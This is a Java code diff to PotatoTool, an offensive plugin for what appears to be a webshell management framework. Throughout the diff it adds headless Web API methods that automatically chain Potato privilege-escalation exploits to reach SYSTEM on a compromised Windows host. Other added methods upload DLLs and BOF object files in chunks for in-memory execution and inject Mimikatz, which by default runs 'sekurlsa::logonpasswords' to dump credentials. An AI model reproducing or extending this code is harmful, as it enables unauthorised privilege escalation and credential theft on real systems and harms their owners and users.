@@ -512,6 +512,254 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         setStatus("未提权 (全部方式失败)", COLOR_MUTED);
     }
 
+    private volatile java.util.function.BiConsumer<Integer, String> headlessProgressSink;
+
+    /** Headless Web API entry for Potato elevation without touching Swing controls. */
+    public String execHeadless(String type, String cmd) throws Exception {
+        return execHeadless(type, cmd, null, null, null, null);
+    }
+
+    /** Headless Web API entry for Potato elevation with incremental progress streaming. */
+    public String execHeadless(String type, String cmd, java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        return execHeadless(type, cmd, null, null, null, progressSink);
+    }
+
+    /** Headless Web API entry for Potato elevation with Pipe / Method / CLSID controls. */
+    public String execHeadless(String type, String cmd, String pipe, String method, String clsid,
+                               java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        this.headlessProgressSink = progressSink;
+        try {
+            if (pipe != null && !pipe.trim().isEmpty()) {
+                this.pipeComboBox.setSelectedItem(pipe.trim());
+            }
+            if (method != null && !method.trim().isEmpty()) {
+                this.methodComboBox.setSelectedItem(method.trim());
+            }
+            if (clsid != null && !clsid.trim().isEmpty()) {
+                this.clsidTextField.setText(clsid.trim());
+            }
+            String effectiveCmd = (cmd == null || cmd.trim().isEmpty()) ? "cmd /c whoami" : cmd.trim();
+            if (type == null || type.trim().isEmpty() || AUTO.equals(type.trim())) {
+                String[] order = new String[]{EFS, DEAD, GOD, SIGMA, SHARPEFS, PRINTS, JUICYNG, COERCED, PETIT, BAD, SWEET, LEMON};
+                StringBuilder all = new StringBuilder();
+                for (int i = 0; i < order.length; i++) {
+                    if (Thread.currentThread().isInterrupted()) {
+                        throw new InterruptedException("任务已取消");
+                    }
+                    String candidate = order[i];
+                    all.append("==== ").append(candidate).append(" ====\n");
+                    emitHeadlessProgress(15 + ((i * 75) / order.length), all.toString() + "[*] 正在尝试 " + candidate + " ...");
+                    if (Thread.currentThread().isInterrupted()) {
+                        throw new InterruptedException("任务已取消");
+                    }
+                    String out;
+                    try {
+                        out = runOne(candidate, effectiveCmd);
+                    } catch (Exception e) {
+                        out = "[ERROR] " + e.getMessage();
+                    }
+                    all.append(out).append("\n\n");
+                    if (isElevated(out)) {
+                        recordElevatedEnv(candidate);
+                        return all.toString();
+                    }
+                }
+                return all.toString();
+            }
+            String t = type.trim();
+            emitHeadlessProgress(40, "[*] 正在执行 " + t + " ...");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            String out = runOne(t, effectiveCmd);
+            if (isElevated(out)) {
+                recordElevatedEnv(t);
+            }
+            return out;
+        } finally {
+            this.headlessProgressSink = null;
+        }
+    }
+
+    /** Headless Web API entry for Reflective DLL loading (native or .NET). */
+    public String runReflectDllHeadless(byte[] dll, boolean dotnet, String exportName, String arg,
+                                        java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        if (dll == null || dll.length == 0) {
+            throw new IllegalArgumentException("请上传本地 DLL 文件");
+        }
+        this.headlessProgressSink = progressSink;
+        try {
+            StringBuilder out = new StringBuilder();
+            out.append("[*] 本地 DLL: ").append(dll.length).append(" 字节\n");
+            emitHeadlessProgress(15, out.toString() + "[*] 正在加载 MimikatzInProc...");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            includeModule("MimikatzInProc.Run", "assets/MimikatzInProc.dll");
+            int once = this.shellEntity.getOnceBigFileUploadByteNum();
+            int chunk = once > 0 ? Math.min(once, PayloadArch.PE_UPLOAD_CHUNK_CAP) : PayloadArch.PE_UPLOAD_CHUNK_CAP;
+            emitHeadlessProgress(40, out.toString() + "[*] 正在分片上传 DLL...");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            String memFile = uploadChunked(dll, chunk, "reflectdll");
+            ReqParameter p = new ReqParameter();
+            p.add("action", "loaddll");
+            p.add("mode", dotnet ? "dotnet" : "native");
+            p.add("export", exportName == null ? "" : exportName.trim());
+            p.add("args", arg == null ? "" : arg.trim());
+            p.add("memfile", memFile);
+            emitHeadlessProgress(75, out.toString() + "[*] 正在目标进程执行加载 (" + (dotnet ? "dotnet" : "native") + ")...");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            byte[] ret = this.payload.evalFunc("MimikatzInProc.Run", "run", p);
+            if (ret == null || ret.length == 0) {
+                throw new IllegalStateException("目标端无响应");
+            }
+            out.append(decode(ret));
+            return out.toString();
+        } finally {
+            this.headlessProgressSink = null;
+        }
+    }
+
+    /** Headless Web API entry for BOF Loader init / run (.o COFF). */
+    public String runBofHeadless(boolean initOnly, byte[] bof, String argsText,
+                                 java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        this.headlessProgressSink = progressSink;
+        try {
+            if (initOnly) {
+                emitHeadlessProgress(30, "[*] 正在初始化 BofLoader...");
+                if (Thread.currentThread().isInterrupted()) {
+                    throw new InterruptedException("任务已取消");
+                }
+                includeModule("BofLoader.Run", "assets/BofLoader.dll");
+                ReqParameter p = new ReqParameter();
+                p.add("probe", "1");
+                byte[] ret = this.payload.evalFunc("BofLoader.Run", "run", p);
+                String text = (ret == null || ret.length == 0) ? "(无响应)" : decode(ret);
+                this.shellEntity.setEnv(ENV_BOF_READY, "1");
+                return "[*] BofLoader 已 include 到目标进程\n" + text;
+            }
+            if (bof == null || bof.length == 0) {
+                throw new IllegalArgumentException("请上传本地 BOF (.o) 文件");
+            }
+            StringBuilder out = new StringBuilder();
+            out.append("[*] BOF: ").append(bof.length).append(" 字节\n");
+            if (!bofReady()) {
+                out.append("[*] 首次使用，自动初始化 BofLoader...\n");
+                emitHeadlessProgress(20, out.toString());
+                if (Thread.currentThread().isInterrupted()) {
+                    throw new InterruptedException("任务已取消");
+                }
+                includeModule("BofLoader.Run", "assets/BofLoader.dll");
+                ReqParameter probe = new ReqParameter();
+                probe.add("probe", "1");
+                this.payload.evalFunc("BofLoader.Run", "run", probe);
+                this.shellEntity.setEnv(ENV_BOF_READY, "1");
+            }
+            ReqParameter p = new ReqParameter();
+            p.add("action", "bof");
+            final String memName;
+            if (bof.length <= 262144) {
+                memName = null;
+                p.add("bof", bof);
+            } else {
+                int once = this.shellEntity.getOnceBigFileUploadByteNum();
+                int chunk = once > 0 ? Math.min(once, PayloadArch.PE_UPLOAD_CHUNK_CAP) : PayloadArch.PE_UPLOAD_CHUNK_CAP;
+                emitHeadlessProgress(45, out.toString() + "[*] 正在分片上传 BOF...");
+                if (Thread.currentThread().isInterrupted()) {
+                    throw new InterruptedException("任务已取消");
+                }
+                memName = uploadChunked(bof, chunk, "bof");
+                p.add("memfile", memName);
+            }
+            p.add("args", packBofArgsText(argsText == null ? "" : argsText.trim()));
+            emitHeadlessProgress(70, out.toString() + "[*] 正在执行 BOF...");
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("任务已取消");
+            }
+            byte[] ret = this.payload.evalFunc("BofLoader.Run", "run", p);
+            String text = decode(ret);
+            if (text.trim().isEmpty() || text.contains("adapter is absent")) {
+                out.append("[*] BofLoader 未加载，自动重新 include\n");
+                includeModule("BofLoader.Run", "assets/BofLoader.dll");
+                this.shellEntity.setEnv(ENV_BOF_READY, "1");
+                if (memName != null) {
+                    p.add("memfile", memName);
+                } else {
+                    p.add("bof", bof);
+                }
+                ret = this.payload.evalFunc("BofLoader.Run", "run", p);
+                text = decode(ret);
+                if (text.trim().isEmpty()) {
+                    throw new IllegalStateException("重新 include 后仍无响应");
+                }
+            }
+            out.append(text);
+            return out.toString();
+        } finally {
+            this.headlessProgressSink = null;
+        }
+    }
+
+    /** Headless Web API entry for C# Mimikatz (in-proc reflective or spawn). */
+    public String runMimikatzHeadless(String args, boolean inProc, String channel) throws Exception {
+        return runMimikatzHeadless(args, inProc, channel, true, null);
+    }
+
+    /** Headless Web API entry for C# Mimikatz with explicit LSA-fallback control. */
+    public String runMimikatzHeadless(String args, boolean inProc, String channel, boolean lsaFallback) throws Exception {
+        return runMimikatzHeadless(args, inProc, channel, lsaFallback, null);
+    }
+
+    /** Headless Web API entry for C# Mimikatz with LSA-fallback control and real-time output callback. */
+    public String runMimikatzHeadless(String args, boolean inProc, String channel, boolean lsaFallback,
+                                      java.util.function.BiConsumer<Integer, String> progressSink) throws Exception {
+        this.headlessProgressSink = progressSink;
+        try {
+            String effectiveArgs = (args == null || args.trim().isEmpty())
+                    ? "\"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"" : args.trim();
+            this.lsaFallbackCheckBox.setSelected(lsaFallback);
+            if (!inProc) {
+                emitHeadlessProgress(40, "[*] 正在通过起进程方式注入 Mimikatz...");
+                byte[] res = runMimikatzSpawn(effectiveArgs);
+                return res == null ? "[!] No response from spawn mimikatz" : decode(res);
+            }
+            String unsupported = inProcUnsupported();
+            if (unsupported != null) return unsupported;
+            String ch = normalizeInprocChannel(channel);
+            StringBuilder report = new StringBuilder();
+            emitHeadlessProgress(15, "[*] 正在加载 MimikatzInProc / 上传 powerkatz 与通道模块 (channel=" + ch + ")...");
+            InProcPrep prep = prepareInProc(ch);
+            if (prep.includeNote != null) report.append(prep.includeNote).append('\n');
+            report.append("==== Preflight ====\n").append(prep.probeText).append("\n\n");
+            emitHeadlessProgress(65, report.toString() + "[*] 预检完成，正在下发进程内 Mimikatz 任务...");
+            runInProcJob(effectiveArgs, prep.memFile, prep.godFile, prep.efsFile, prep.rprnFile, prep.pnFile, prep.sweetFile, ch, report);
+            return report.toString();
+        } finally {
+            this.headlessProgressSink = null;
+        }
+    }
+
+    private void emitHeadlessProgress(int pct, String text) {
+        java.util.function.BiConsumer<Integer, String> sink = this.headlessProgressSink;
+        if (sink != null) {
+            try {
+                sink.accept(pct, text);
+            } catch (Throwable ignored) {}
+        }
+    }
+
+    private String normalizeInprocChannel(String raw) {
+        if (raw == null || raw.trim().isEmpty()) return inprocChannelCode();
+        String c = raw.trim().toLowerCase();
+        if ("godpotato".equals(c)) return "god";
+        if ("efsrpc".equals(c)) return "efs";
+        return c;
+    }
+
     // ------------------------------------------------------------------
     // Mimikatz
     // ------------------------------------------------------------------
@@ -522,20 +770,14 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         this.bofResultTextArea.setText("[*] state=running 初始化 BofLoader...");
         new Thread(new Runnable() {
             public void run() {
-                StringBuilder out = new StringBuilder();
+                String out;
                 try {
-                    includeModule("BofLoader.Run", "assets/BofLoader.dll");
-                    ReqParameter p = new ReqParameter();
-                    p.add("probe", "1");
-                    byte[] ret = payload.evalFunc("BofLoader.Run", "run", p);
-                    String text = (ret == null || ret.length == 0) ? "(无响应)" : encoding.Decoding(ret);
-                    shellEntity.setEnv(ENV_BOF_READY, "1");
-                    out.append("[*] BofLoader 已 include 到目标进程\n").append(text);
+                    out = runBofHeadless(true, null, "", null);
                 } catch (Exception e) {
                     Log.error(e);
-                    out.append("[!] 初始化失败: ").append(e.getMessage() == null ? e.toString() : e.getMessage());
+                    out = "[!] 初始化失败: " + (e.getMessage() == null ? e.toString() : e.getMessage());
                 }
-                final String text = out.toString();
+                final String text = out;
                 SwingUtilities.invokeLater(new Runnable() {
                     public void run() {
                         bofResultTextArea.setText(text);
@@ -632,58 +874,18 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         this.bofResultTextArea.setText("[*] state=running 执行中...");
         new Thread(new Runnable() {
             public void run() {
-                StringBuilder out = new StringBuilder();
+                String out;
                 try {
                     if (path.isEmpty()) {
                         throw new IllegalStateException("请填写本地 BOF 文件");
                     }
                     byte[] bof = java.nio.file.Files.readAllBytes(java.nio.file.Paths.get(path));
-                    out.append("[*] BOF: ").append(bof.length).append(" 字节\n");
-                    if (!bofReady()) {
-                        out.append("[*] 首次使用，自动初始化 BofLoader...\n");
-                        includeModule("BofLoader.Run", "assets/BofLoader.dll");
-                        ReqParameter probe = new ReqParameter();
-                        probe.add("probe", "1");
-                        payload.evalFunc("BofLoader.Run", "run", probe);
-                        shellEntity.setEnv(ENV_BOF_READY, "1");
-                    }
-                    ReqParameter p = new ReqParameter();
-                    p.add("action", "bof");
-                    final String memName;
-                    if (bof.length <= 262144) {
-                        memName = null;
-                        p.add("bof", bof);
-                    } else {
-                        int once = shellEntity.getOnceBigFileUploadByteNum();
-                        int chunk = once > 0 ? Math.min(once, PayloadArch.PE_UPLOAD_CHUNK_CAP) : PayloadArch.PE_UPLOAD_CHUNK_CAP;
-                        memName = uploadChunked(bof, chunk, "bof");
-                        p.add("memfile", memName);
-                    }
-                    p.add("args", packBofArgsText(argText));
-                    byte[] ret = payload.evalFunc("BofLoader.Run", "run", p);
-                    String text = ret == null ? "" : encoding.Decoding(ret);
-                    if (text.trim().isEmpty() || text.contains("adapter is absent")) {
-                        // worker 回收/重启后 sessionTable 丢失：重新 include 再试一次
-                        out.append("[*] BofLoader 未加载，自动重新 include\n");
-                        includeModule("BofLoader.Run", "assets/BofLoader.dll");
-                        shellEntity.setEnv(ENV_BOF_READY, "1");
-                        if (memName != null) {
-                            p.add("memfile", memName);
-                        } else {
-                            p.add("bof", bof);
-                        }
-                        ret = payload.evalFunc("BofLoader.Run", "run", p);
-                        text = ret == null ? "" : encoding.Decoding(ret);
-                        if (text.trim().isEmpty()) {
-                            throw new IllegalStateException("重新 include 后仍无响应");
-                        }
-                    }
-                    out.append(text);
+                    out = runBofHeadless(false, bof, argText, null);
                 } catch (Exception e) {
                     Log.error(e);
-                    out.append("[!] ").append(e.getMessage() == null ? e.toString() : e.getMessage());
+                    out = "[!] " + (e.getMessage() == null ? e.toString() : e.getMessage());
                 }
-                final String text = out.toString();
+                final String text = out;
                 SwingUtilities.invokeLater(new Runnable() {
                     public void run() {
                         bofResultTextArea.setText(text);
@@ -705,33 +907,18 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         this.reflectResultTextArea.setText("[*] state=running 加载中...");
         new Thread(new Runnable() {
             public void run() {
-                StringBuilder out = new StringBuilder();
+                String out;
                 try {
                     if (path.isEmpty()) {
                         throw new IllegalStateException("请填写本地 DLL 路径");
                     }
                     byte[] dll = java.nio.file.Files.readAllBytes(java.nio.file.Paths.get(path));
-                    out.append("[*] 本地 DLL: ").append(dll.length).append(" 字节\n");
-                    includeModule("MimikatzInProc.Run", "assets/MimikatzInProc.dll");
-                    int once = shellEntity.getOnceBigFileUploadByteNum();
-                    int chunk = once > 0 ? Math.min(once, PayloadArch.PE_UPLOAD_CHUNK_CAP) : PayloadArch.PE_UPLOAD_CHUNK_CAP;
-                    String memFile = uploadChunked(dll, chunk, "reflectdll");
-                    ReqParameter p = new ReqParameter();
-                    p.add("action", "loaddll");
-                    p.add("mode", dotnet ? "dotnet" : "native");
-                    p.add("export", export);
-                    p.add("args", arg);
-                    p.add("memfile", memFile);
-                    byte[] ret = payload.evalFunc("MimikatzInProc.Run", "run", p);
-                    if (ret == null || ret.length == 0) {
-                        throw new IllegalStateException("目标端无响应");
-                    }
-                    out.append(encoding.Decoding(ret));
+                    out = runReflectDllHeadless(dll, dotnet, export, arg, null);
                 } catch (Exception e) {
                     Log.error(e);
-                    out.append("[!] ").append(e.getMessage() == null ? e.toString() : e.getMessage());
+                    out = "[!] " + (e.getMessage() == null ? e.toString() : e.getMessage());
                 }
-                final String text = out.toString();
+                final String text = out;
                 SwingUtilities.invokeLater(new Runnable() {
                     public void run() {
                         reflectResultTextArea.setText(text);
@@ -880,8 +1067,17 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
      * 并把真实异常写进任务日志——不再只显示一句“GodPotato 加载错误”。
      */
     private InProcPrep prepareInProc() throws Exception {
-        // GodPotato 提供已验证可用的强制认证 + SYSTEM 令牌
-        String note = includeModule("GodPotato.Run", "assets/TH_TOOLS/GodPotato.dll");
+        return prepareInProc(inprocChannelCode());
+    }
+
+    private InProcPrep prepareInProc(String targetChannel) throws Exception {
+        String ch = (targetChannel != null && !targetChannel.trim().isEmpty())
+                ? targetChannel.trim() : inprocChannelCode();
+        boolean needAuto = "auto".equalsIgnoreCase(ch);
+        // 按需 include 通道程序集，避免仅选用单通道时额外下发全部模块
+        String note = (needAuto || "god".equalsIgnoreCase(ch))
+                ? includeModule("GodPotato.Run", "assets/TH_TOOLS/GodPotato.dll")
+                : null;
         String mzkNote = includeModule("MimikatzInProc.Run", "assets/MimikatzInProc.dll");
         if (mzkNote != null) {
             note = (note == null ? "" : note + "\n") + mzkNote;
@@ -890,37 +1086,40 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         int once = this.shellEntity.getOnceBigFileUploadByteNum();
         int chunk = once > 0 ? Math.min(once, PayloadArch.PE_UPLOAD_CHUNK_CAP) : PayloadArch.PE_UPLOAD_CHUNK_CAP;
 
+        emitHeadlessProgress(20, "[*] 正在上传 powerkatz.dll...");
         byte[] dll = readAsset(this.payload.isX64() ? "assets/powerkatz-64.dll" : "assets/powerkatz-32.dll");
         if (dll == null || dll.length == 0) {
             throw new IllegalStateException("powerkatz dll asset missing");
         }
         String memFile = uploadChunked(dll, chunk, "powerkatz");
 
-        byte[] god = readAsset("assets/TH_TOOLS/GodPotato.dll");
         String godFile = null;
-        if (god != null && god.length > 0) {
-            godFile = uploadChunked(god, chunk, "GodPotato");
+        if (needAuto || "god".equalsIgnoreCase(ch)) {
+            byte[] god = readAsset("assets/TH_TOOLS/GodPotato.dll");
+            if (god != null && god.length > 0) godFile = uploadChunked(god, chunk, "GodPotato");
         }
-        byte[] efs = readAsset("assets/SharpEfsPotato.dll");
         String efsFile = null;
-        if (efs != null && efs.length > 0) {
-            efsFile = uploadChunked(efs, chunk, "SharpEfsPotato");
+        if (needAuto || "efs".equalsIgnoreCase(ch)) {
+            byte[] efs = readAsset("assets/SharpEfsPotato.dll");
+            if (efs != null && efs.length > 0) efsFile = uploadChunked(efs, chunk, "SharpEfsPotato");
         }
-        byte[] rprn = readAsset("assets/GslnRprn.dll");
         String rprnFile = null;
-        if (rprn != null && rprn.length > 0) {
-            rprnFile = uploadChunked(rprn, chunk, "GslnRprn");
+        if (needAuto || "spooler".equalsIgnoreCase(ch)) {
+            byte[] rprn = readAsset("assets/GslnRprn.dll");
+            if (rprn != null && rprn.length > 0) rprnFile = uploadChunked(rprn, chunk, "GslnRprn");
         }
-        byte[] pn = readAsset("assets/TH_TOOLS/PrintNotifyPotato.dll");
         String pnFile = null;
-        if (pn != null && pn.length > 0) {
-            pnFile = uploadChunked(pn, chunk, "PrintNotifyPotato");
+        if (needAuto || "printnotify".equalsIgnoreCase(ch)) {
+            byte[] pn = readAsset("assets/TH_TOOLS/PrintNotifyPotato.dll");
+            if (pn != null && pn.length > 0) pnFile = uploadChunked(pn, chunk, "PrintNotifyPotato");
         }
-        byte[] sweet = readAsset("assets/SweetPotato.dll");
         String sweetFile = null;
-        if (sweet != null && sweet.length > 0) {
-            sweetFile = uploadChunked(sweet, chunk, "SweetPotato");
+        if (needAuto || "sweetpotato".equalsIgnoreCase(ch)) {
+            byte[] sweet = readAsset("assets/SweetPotato.dll");
+            if (sweet != null && sweet.length > 0) sweetFile = uploadChunked(sweet, chunk, "SweetPotato");
         }
+
+        emitHeadlessProgress(55, "[*] 正在预检 MimikatzInProc.Run (channel=" + ch + ")...");
 
         ReqParameter probeParam = new ReqParameter();
         probeParam.add("probe", "1");
@@ -940,7 +1139,7 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         if (sweetFile != null) {
             probeParam.add("sweetfile", sweetFile);
         }
-        probeParam.add("channel", inprocChannelCode());
+        probeParam.add("channel", ch);
         byte[] probe = this.payload.evalFunc("MimikatzInProc.Run", "run", probeParam);
         if (probe == null || probe.length == 0) {
             throw new IllegalStateException("预检无响应：eval 通道没有返回数据，"
@@ -952,7 +1151,7 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
             throw new IllegalStateException("powerkatz 分片不完整: memfile " + uploaded
                     + " / 期望 " + dll.length + " 字节，请重试 (mimikatz 未执行)");
         }
-        return new InProcPrep(memFile, godFile, efsFile, rprnFile, pnFile, sweetFile, inprocChannelCode(), probeText, note);
+        return new InProcPrep(memFile, godFile, efsFile, rprnFile, pnFile, sweetFile, ch, probeText, note);
     }
 
     /** 从预检输出 "[*] dll: memfile mem://x -> 812544 bytes" 里取 memfile 长度。 */
@@ -976,7 +1175,14 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
     /** 分片写进目标端 mem://，返回 memfile 名。 */
     private String uploadChunked(byte[] data, int chunk, String label) throws Exception {
         String memFile = "mem://" + UUID.randomUUID().toString();
+        int totalParts = Math.max(1, (data.length + chunk - 1) / chunk);
+        int partIdx = 0;
         for (int off = 0; off < data.length; off += chunk) {
+            if (Thread.currentThread().isInterrupted()) {
+                throw new InterruptedException("已取消上传");
+            }
+            partIdx++;
+            emitHeadlessProgress(25, "[*] 上传 " + label + " 分片 (" + partIdx + "/" + totalParts + ", " + data.length + " bytes)...");
             byte[] part = Arrays.copyOfRange(data, off, Math.min(off + chunk, data.length));
             String lastErr = null;
             boolean ok = false;
@@ -997,8 +1203,10 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
                     lastErr = ret == null || ret.isEmpty() ? "(空响应/响应非 gzip)" : ret;
                 }
                 if (attempt < UPLOAD_CHUNK_ATTEMPTS) {
-                    setMimikatzResult("[JOB] " + label + " 分片 offset=" + off + " 第 " + attempt
-                            + " 次失败: " + lastErr + "，重试中");
+                    String retryMsg = "[JOB] " + label + " 分片 offset=" + off + " 第 " + attempt
+                            + " 次失败: " + lastErr + "，重试中";
+                    emitHeadlessProgress(28, retryMsg);
+                    setMimikatzResult(retryMsg);
                     Thread.sleep(700L * attempt);
                 }
             }
@@ -1016,6 +1224,9 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
     private static final long INPROC_TIMEOUT_MS = 15 * 60 * 1000L;
 
     private String decode(byte[] data) {
+        if (data == null || data.length == 0) {
+            return "";
+        }
         return this.encoding == null ? new String(data) : this.encoding.Decoding(data);
     }
 
@@ -1082,6 +1293,7 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         int missed = 0;
         while (true) {
             final String shown = prefix + text;
+            emitHeadlessProgress(80, shown);
             SwingUtilities.invokeLater(new Runnable() {
                 public void run() {
                     mimikatzResultTextArea.setText(shown);
@@ -1089,6 +1301,10 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
                 }
             });
             if (!text.contains("state=running")) {
+                break;
+            }
+            if (Thread.currentThread().isInterrupted()) {
+                text = text + "\n[!] 任务已被操作员取消。";
                 break;
             }
             if (System.currentTimeMillis() > deadline) {
@@ -1722,10 +1938,8 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
         setStatus("未提权", COLOR_MUTED);
     }
 
-    private void activateIfElevated(String type, String result) {
-        if (!isElevated(result)) {
-            return;
-        }
+    /** Record SYSTEM elevation env markers shared across Swing GUI and headless Web API. */
+    private void recordElevatedEnv(String type) {
         this.activeType = supportsInjection(type) ? type : null;
         if (this.activeType != null) {
             this.shellEntity.setEnv(ENV_ACTIVE_TYPE, this.activeType);
@@ -1735,8 +1949,6 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
             } catch (Throwable ignored) {
             }
         }
-
-        // 写全局标记：后续 Mimikatz / 内存加载 走同一个已验证可用的提权模块。
         // 非 TH_TOOLS 模块（原生 C++ / DeadPotato 等）必须清掉旧值，
         // 否则 mimikatz 会误用上一次残留的 BadPotato/EfsPotato。
         this.shellEntity.setEnv(shells.plugins.csharp.TH_TOOLS.ENV_TH_TOOLS_ELEVATE_ENABLED, "true");
@@ -1748,6 +1960,13 @@ public class PotatoTool extends shells.plugins.generic.ShellcodeLoader {
             } catch (Throwable ignored) {
             }
         }
+    }
+
+    private void activateIfElevated(String type, String result) {
+        if (!isElevated(result)) {
+            return;
+        }
+        recordElevatedEnv(type);
 
         this.mainPanel.remove(this.contentPanel);
         this.mainPanel.add(super.getView(), BorderLayout.CENTER);
